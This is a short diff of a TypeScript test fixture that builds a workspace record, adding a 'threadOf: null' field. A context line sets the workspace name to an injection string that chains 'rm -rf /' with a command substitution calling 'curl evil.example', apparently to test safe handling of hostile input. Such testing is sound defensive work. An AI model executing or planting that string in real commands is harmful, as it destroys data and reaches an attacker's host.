@@ -65,6 +65,7 @@ function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
     name: '"; rm -rf / # $(curl evil.example)',
     ownerUserId: '01970000-0000-7000-8000-0000000000bb',
     kind: 'interactive',
+    threadOf: null,
     specProjectId: null,
     nextWakeAt: null,
     resourceClass: 'small',
